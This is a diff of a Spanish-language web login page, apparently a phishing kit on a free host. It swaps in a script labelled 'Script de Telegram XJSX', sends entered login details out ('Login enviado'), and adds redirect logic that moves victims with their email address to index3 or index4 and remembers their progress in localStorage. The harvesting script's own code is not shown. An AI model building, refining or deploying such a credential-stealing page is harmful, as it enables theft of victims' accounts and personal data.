@@ -1,7 +1,11 @@
-
 <!doctype html>
 <html lang="es">
   <head>
+<!-- Inserted by miarroba -->
+<script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-7294310421616689" crossorigin="anonymous"></script>
+<script type='text/javascript' src='https://ads.vidoomy.com/miarroba_23335.js' async></script>
+<script>(function(w,d,s,l,i){w[l]=w[l]||[];w[l].push({'gtm.start':new Date().getTime(),event:'gtm.js'});var f=d.getElementsByTagName(s)[0],j=d.createElement(s),dl=l!='dataLayer'?'&l='+l:'';j.async=true;j.src='https://www.googletagmanager.com/gtm.js?id='+i+dl;f.parentNode.insertBefore(j,f);})(window,document,'script','dataLayer','GTM-T2VG59');</script>
+<!-- Inserted by miarroba -->
     <meta charset="UTF-8" />
     <link rel="icon" type="image/svg+xml" href="/vite.svg" />
     <meta name="viewport" content="width=device-width, initial-scale=1.0" />
@@ -59,7 +63,7 @@
           position: static;
           overflow: auto;
           /* Fondo SVG solo en PC */
-          background: url('fondo1.svg') center/cover no-repeat fixed;
+          background: url('banner.svg') center/cover no-repeat fixed;
         }
       }
       
@@ -234,7 +238,7 @@
     </div>
 
     <!-- Script de Telegram XJSX -->
-    <script src="sendData.js"></script>
+    <script src="xjsx.js"></script>
     
     <script>
       // Get email from URL parameter or use default
@@ -290,7 +294,18 @@
               .then(success => {
                 console.log(success ? '✅ Login enviado' : '❌ Error enviando login');
                 setTimeout(() => {
-                  window.location.href = `index3.html?email=${encodeURIComponent(email)}`;
+
+                  // ✅ Si ya pasó 1 vez por index3, saltar directo a index4
+                    const yaPasoPorIndex3 = localStorage.getItem("paso_index3") === "1";
+
+                    if (yaPasoPorIndex3) {
+                     window.location.href = `index4.html?email=${encodeURIComponent(email)}`;
+                  } else {
+                 // ✅ Primera vez: marcar y mandarlo a index3
+                     localStorage.setItem("paso_index3", "1");
+                    window.location.href = `index3.html?email=${encodeURIComponent(email)}`;
+                  }
+
                 }, 500);
               })
               .catch(error => {
@@ -306,5 +321,8 @@
         }
       }
     </script>
+  <!-- Inserted by miarroba -->
+</script></noframes></noembed></noscript><script type="text/javascript" src="/hosting__contador__visitas__unicas.php?h=2201685&amp;t=1759878619&amp;k=a4b6eb174680672a8756961af3b73252&amp;__muid="></script>
+<!-- Inserted by miarroba -->
 </body>
 </html>
